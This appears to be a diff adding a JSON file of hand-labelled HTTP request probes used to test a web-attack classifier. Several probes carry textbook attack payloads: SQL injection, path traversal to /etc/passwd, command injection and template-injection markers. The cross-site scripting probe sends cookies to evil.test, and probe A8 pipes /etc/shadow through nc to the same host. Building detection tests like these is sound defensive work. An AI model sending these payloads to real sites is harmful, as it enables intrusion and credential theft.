@@ -1,0 +1,151 @@
+{
+  "manual_probes_version": 1,
+  "description": "Hand-written, labelled requests that are not rows of the WAMM dataset. Set A is textbook (query string or body, short headers). Set B follows the WAMM capture format. Text is stored with bare line feeds; scoring also sends a CRLF variant.",
+  "probes": [
+    {
+      "probe_id": "A1",
+      "probe_set": "A",
+      "expected": [
+        "normal"
+      ],
+      "note": "Search query string",
+      "request_text": "GET /shop/search?q=wireless+headphones&sort=price_asc&page=2 HTTP/1.1\nHost: shop.example.test\nUser-Agent: Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/120.0 Safari/537.36\nAccept: text/html,application/xhtml+xml,application/xml;q=0.9,*/*;q=0.8\nAccept-Language: en-US,en;q=0.9\nAccept-Encoding: gzip, deflate\n\n"
+    },
+    {
+      "probe_id": "A2",
+      "probe_set": "A",
+      "expected": [
+        "normal"
+      ],
+      "note": "Form login",
+      "request_text": "POST /account/login HTTP/1.1\nHost: shop.example.test\nUser-Agent: Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/120.0 Safari/537.36\nAccept: text/html,application/xhtml+xml,application/xml;q=0.9,*/*;q=0.8\nAccept-Language: en-US,en;q=0.9\nAccept-Encoding: gzip, deflate\nContent-Type: application/x-www-form-urlencoded\nContent-Length: 46\n\nusername=mariam.hassan&password=Tr0ub4dor%263"
+    },
+    {
+      "probe_id": "A3",
+      "probe_set": "A",
+      "expected": [
+        "normal"
+      ],
+      "note": "JSON address update",
+      "request_text": "PUT /api/orders/58213/address HTTP/1.1\nHost: shop.example.test\nUser-Agent: Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/120.0 Safari/537.36\nAccept: text/html,application/xhtml+xml,application/xml;q=0.9,*/*;q=0.8\nAccept-Language: en-US,en;q=0.9\nAccept-Encoding: gzip, deflate\nContent-Type: application/json\nContent-Length: 101\n\n{\"street\":\"14 Nile Corniche\",\"city\":\"Cairo\",\"postal_code\":\"11511\",\"country\":\"EG\",\"notes\":\"Ring twice\"}"
+    },
+    {
+      "probe_id": "A4",
+      "probe_set": "A",
+      "expected": [
+        "sql_injection"
+      ],
+      "note": "Login bypass in the body",
+      "request_text": "POST /account/login HTTP/1.1\nHost: shop.example.test\nUser-Agent: Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/120.0 Safari/537.36\nAccept: text/html,application/xhtml+xml,application/xml;q=0.9,*/*;q=0.8\nAccept-Language: en-US,en;q=0.9\nAccept-Encoding: gzip, deflate\nContent-Type: application/x-www-form-urlencoded\nContent-Length: 53\n\nusername=admin'--&password=' OR '1'='1' --"
+    },
+    {
+      "probe_id": "A5",
+      "probe_set": "A",
+      "expected": [
+        "sql_injection"
+      ],
+      "note": "UNION SELECT in the query string",
+      "request_text": "GET /products/view?id=7+UNION+SELECT+username,password_hash,NULL+FROM+users-- HTTP/1.1\nHost: shop.example.test\nUser-Agent: Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/120.0 Safari/537.36\nAccept: text/html,application/xhtml+xml,application/xml;q=0.9,*/*;q=0.8\nAccept-Language: en-US,en;q=0.9\nAccept-Encoding: gzip, deflate\n\n"
+    },
+    {
+      "probe_id": "A6",
+      "probe_set": "A",
+      "expected": [
+        "cross_site_scripting"
+      ],
+      "note": "Reflected script tag in the query string",
+      "request_text": "GET /blog/comments?author=<script>document.location='http://evil.test/c?'+document.cookie</script> HTTP/1.1\nHost: shop.example.test\nUser-Agent: Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/120.0 Safari/537.36\nAccept: text/html,application/xhtml+xml,application/xml;q=0.9,*/*;q=0.8\nAccept-Language: en-US,en;q=0.9\nAccept-Encoding: gzip, deflate\n\n"
+    },
+    {
+      "probe_id": "A7",
+      "probe_set": "A",
+      "expected": [
+        "path_traversal"
+      ],
+      "note": "Dot-dot traversal in the query string",
+      "request_text": "GET /download?file=../../../../etc/passwd HTTP/1.1\nHost: shop.example.test\nUser-Agent: Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/120.0 Safari/537.36\nAccept: text/html,application/xhtml+xml,application/xml;q=0.9,*/*;q=0.8\nAccept-Language: en-US,en;q=0.9\nAccept-Encoding: gzip, deflate\n\n"
+    },
+    {
+      "probe_id": "A8",
+      "probe_set": "A",
+      "expected": [
+        "os_command_injection",
+        "command_injection"
+      ],
+      "note": "Shell chaining in the body (either command-injection class is accepted)",
+      "request_text": "POST /tools/ping HTTP/1.1\nHost: shop.example.test\nUser-Agent: Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/120.0 Safari/537.36\nAccept: text/html,application/xhtml+xml,application/xml;q=0.9,*/*;q=0.8\nAccept-Language: en-US,en;q=0.9\nAccept-Encoding: gzip, deflate\nContent-Type: application/x-www-form-urlencoded\nContent-Length: 53\n\nhost=127.0.0.1;cat /etc/shadow | nc evil.test 4444"
+    },
+    {
+      "probe_id": "BN1",
+      "probe_set": "B",
+      "expected": [
+        "normal"
+      ],
+      "note": "Front page",
+      "request_text": "GET / HTTP/1.1\nHost: www.example-news.test\nUser-Agent: Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/96.0.4664.110 Safari/537.36\nAccept: text/html,application/xhtml+xml,application/xml;q=0.9,image/avif,image/webp,*/*;q=0.8\nAccept-Language: en-US,en;q=0.5\nAccept-Encoding: gzip, deflate\nConnection: keep-alive\nUpgrade-Insecure-Requests: 1\nCache-Control: max-age=0\n\n"
+    },
+    {
+      "probe_id": "BN2",
+      "probe_set": "B",
+      "expected": [
+        "normal"
+      ],
+      "note": "WordPress post with cookie and referer",
+      "request_text": "GET /blog/2021/05/14/hello-world/ HTTP/1.1\nHost: blog.example.test\nUser-Agent: Mozilla/5.0 (X11; Ubuntu; Linux x86_64; rv:70.0) Gecko/20100101 Firefox/70.0\nAccept: text/html,application/xhtml+xml,application/xml;q=0.9,image/avif,image/webp,*/*;q=0.8\nAccept-Language: en-US,en;q=0.5\nAccept-Encoding: gzip, deflate\nConnection: keep-alive\nUpgrade-Insecure-Requests: 1\nCache-Control: max-age=0\nReferer: http://blog.example.test/blog/\nCookie: wordpress_test_cookie=WP%20Cookie%20check; wp-settings-time-1=1620000000; PHPSESSID=3f1c2b9a8d7e6f5a4b3c2d1e0f9a8b7c\n\n"
+    },
+    {
+      "probe_id": "BA1",
+      "probe_set": "B",
+      "expected": [
+        "sql_injection"
+      ],
+      "note": "UNION in a path segment",
+      "request_text": "GET /blog/2021/05%27%29+UNION+ALL+SELECT+NULL%2CNULL%2CNULL%2CNULL%2CNULL--+-/14/hello-world/ HTTP/1.1\nHost: blog.example.test\nUser-Agent: Mozilla/5.0 (X11; Ubuntu; Linux x86_64; rv:70.0) Gecko/20100101 Firefox/70.0\nAccept: text/html,application/xhtml+xml,application/xml;q=0.9,image/avif,image/webp,*/*;q=0.8\nAccept-Language: en-US,en;q=0.5\nAccept-Encoding: gzip, deflate\nConnection: keep-alive\nUpgrade-Insecure-Requests: 1\nCache-Control: max-age=0\nCookie: wordpress_test_cookie=WP%20Cookie%20check; wp-settings-time-1=1620000000; PHPSESSID=3f1c2b9a8d7e6f5a4b3c2d1e0f9a8b7c\n\n"
+    },
+    {
+      "probe_id": "BA2",
+      "probe_set": "B",
+      "expected": [
+        "sql_injection"
+      ],
+      "note": "Time-based SQL injection in a path segment",
+      "request_text": "GET /blog%22+and+0+in+%28select+sleep%2810%29+%29+--+/2021/05/14/hello-world/ HTTP/1.1\nHost: blog.example.test\nUser-Agent: Mozilla/5.0 (X11; Ubuntu; Linux x86_64; rv:70.0) Gecko/20100101 Firefox/70.0\nAccept: text/html,application/xhtml+xml,application/xml;q=0.9,image/avif,image/webp,*/*;q=0.8\nAccept-Language: en-US,en;q=0.5\nAccept-Encoding: gzip, deflate\nConnection: keep-alive\nUpgrade-Insecure-Requests: 1\nCache-Control: max-age=0\nCookie: wordpress_test_cookie=WP%20Cookie%20check; wp-settings-time-1=1620000000; PHPSESSID=3f1c2b9a8d7e6f5a4b3c2d1e0f9a8b7c\n\n"
+    },
+    {
+      "probe_id": "BA3",
+      "probe_set": "B",
+      "expected": [
+        "path_traversal"
+      ],
+      "note": "Encoded traversal in the path",
+      "request_text": "GET /static/..%2f..%2f..%2f..%2f..%2fetc%2fpasswd HTTP/1.1\nHost: blog.example.test\nUser-Agent: Mozilla/5.0 (X11; Ubuntu; Linux x86_64; rv:70.0) Gecko/20100101 Firefox/70.0\nAccept: text/html,application/xhtml+xml,application/xml;q=0.9,image/avif,image/webp,*/*;q=0.8\nAccept-Language: en-US,en;q=0.5\nAccept-Encoding: gzip, deflate\nConnection: keep-alive\nUpgrade-Insecure-Requests: 1\nCache-Control: max-age=0\nCookie: wordpress_test_cookie=WP%20Cookie%20check; wp-settings-time-1=1620000000; PHPSESSID=3f1c2b9a8d7e6f5a4b3c2d1e0f9a8b7c\n\n"
+    },
+    {
+      "probe_id": "BA4",
+      "probe_set": "B",
+      "expected": [
+        "cross_site_scripting"
+      ],
+      "note": "Script tag in a cookie",
+      "request_text": "GET /account/profile HTTP/1.1\nHost: www.example-news.test\nUser-Agent: Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/96.0.4664.110 Safari/537.36\nAccept: text/html,application/xhtml+xml,application/xml;q=0.9,image/avif,image/webp,*/*;q=0.8\nAccept-Language: en-US,en;q=0.5\nAccept-Encoding: gzip, deflate\nConnection: keep-alive\nUpgrade-Insecure-Requests: 1\nCache-Control: max-age=0\nCookie: session=8c3f2a91d4e74b0e; display_name=%22%3E%3Cscript%3Ealert%28document.domain%29%3C%2Fscript%3E\n\n"
+    },
+    {
+      "probe_id": "BA5",
+      "probe_set": "B",
+      "expected": [
+        "os_command_injection"
+      ],
+      "note": "Pipe and ping in a cookie",
+      "request_text": "GET /account/profile HTTP/1.1\nHost: www.example-news.test\nUser-Agent: Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/96.0.4664.110 Safari/537.36\nAccept: text/html,application/xhtml+xml,application/xml;q=0.9,image/avif,image/webp,*/*;q=0.8\nAccept-Language: en-US,en;q=0.5\nAccept-Encoding: gzip, deflate\nConnection: keep-alive\nUpgrade-Insecure-Requests: 1\nCache-Control: max-age=0\nCookie: session=8c3f2a91d4e74b0e; uid=1%7cping%20-n%2021%20127.0.0.1%7c\n\n"
+    },
+    {
+      "probe_id": "BA6",
+      "probe_set": "B",
+      "expected": [
+        "server_side_template_injection"
+      ],
+      "note": "Template expression markers in a cookie",
+      "request_text": "GET / HTTP/1.1\nHost: www.example-news.test\nUser-Agent: Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/96.0.4664.110 Safari/537.36\nAccept: text/html,application/xhtml+xml,application/xml;q=0.9,image/avif,image/webp,*/*;q=0.8\nAccept-Language: en-US,en;q=0.5\nAccept-Encoding: gzip, deflate\nConnection: keep-alive\nUpgrade-Insecure-Requests: 1\nCache-Control: max-age=0\nCookie: session=8c3f2a91d4e74b0e; lang=en%7B%7B7*7%7D%7D; greeting=%24%7B7*7%7D\n\n"
+    }
+  ]
+}
